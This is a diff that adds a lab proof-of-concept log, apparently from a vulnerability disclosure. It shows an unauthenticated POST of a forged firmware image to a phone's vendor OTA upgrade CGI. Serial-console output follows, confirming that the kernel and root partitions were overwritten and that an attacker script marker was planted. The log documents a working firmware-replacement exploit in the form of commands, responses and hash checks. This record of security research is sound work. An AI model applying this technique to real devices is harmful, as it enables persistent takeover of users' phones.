@@ -1,0 +1,46 @@
+# Same VM. Lab-only fake NAND: regular files /dev/mtd0..7 + LD_PRELOAD=/lab/mtdfake.so (ioctl MEMGETINFO/MEMERASE/
+# MEMREADOOB emulation, poc/emu/mtdfake.c); vendor httpd restarted with it. httpd, ota-upgrade-cgi, lib/libota.so
+# and the vendor flash_eraseall are the unmodified firmware files.
+# Guest serial console:
+    [LAB] flash.sh done: vendor httpd restarted with LD_PRELOAD=/lab/mtdfake.so
+    192.168.1.179 # OTA started (upgrade) from [::ffff:192.168.1.1]
+    OTA: flash_eraseall started for /dev/mtd3
+
+# Host -> phone TCP 8080, no credentials: POST forged-inner.bin (forged.z minus its 0x60-byte packet header,
+# 41370288 bytes) to /cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit  -  vendor CGI response:
+    HTTP/1.0 200 OK
+    ota_GetCtrlBlock block at offset 0x0 is invalid crc=0xffffffff,summed crc=0xcfab8003
+    ota_GetCtrlBlock Exhausted partition ctrl looking for good blocks
+    Warning - cannot read valid control block...
+    Erase block in ctrl partition at offset 0x0 / Write ctrl info into block at offset 0x0   [... 30 lines omitted: the same erase+write pair for the other 15 control-block copies ...]
+    flash_eraseall started for /dev/mtd3
+    flash_eraseall done for /dev/mtd3
+    flash_eraseall started for /dev/mtd5
+    flash_eraseall done for /dev/mtd5
+    Erase block in ctrl partition at offset 0x0 / Write ctrl info into block at offset 0x0   [... 30 lines omitted: the same erase+write pair for the other 15 control-block copies ...]
+    Software Upgrade Successful. Please Reboot to Activate...
+
+# Guest serial console: /lab/verify.sh
+    files standing in for the NAND partitions
+    partitions that are no longer blank (non-0xFF bytes)
+    mtd1: 159744
+    mtd2: 0
+    mtd3: 2688438
+    mtd4: 0
+    mtd5: 35403290
+    mtd6: 0
+    mtd7: 0
+    MD-5 of the written partitions (busybox md5sum)
+    056db61cb39a5632df24d13f268264e8  /dev/mtd3
+    79c556ee3991e898584c57449c4ba0a7  /dev/mtd5
+    attacker marker inside the root1 (target bank) partition
+    1
+    echo "[B10-16 PoC] attacker script runs as uid=$(id -u)"
+    first bytes written: k1 (zImage code) and root1 (UBI# magic)
+     00 00 a0 e1 00 00 a0 e1
+     55 42 49 23
+    byte comparison of root1 with the uploaded rootfs payload (UBI PEB = 0x20000, EC header = first 64 B)
+    differing bytes: 1477   differing bytes outside the EC headers: 0
+
+# Host side, computed from forged.z (poc/forge_image.py):
+    md5( kernel payload 0x294210 bytes + 0xFF padding to 4 MiB ) = 056db61cb39a5632df24d13f268264e8   <- identical to /dev/mtd3 above
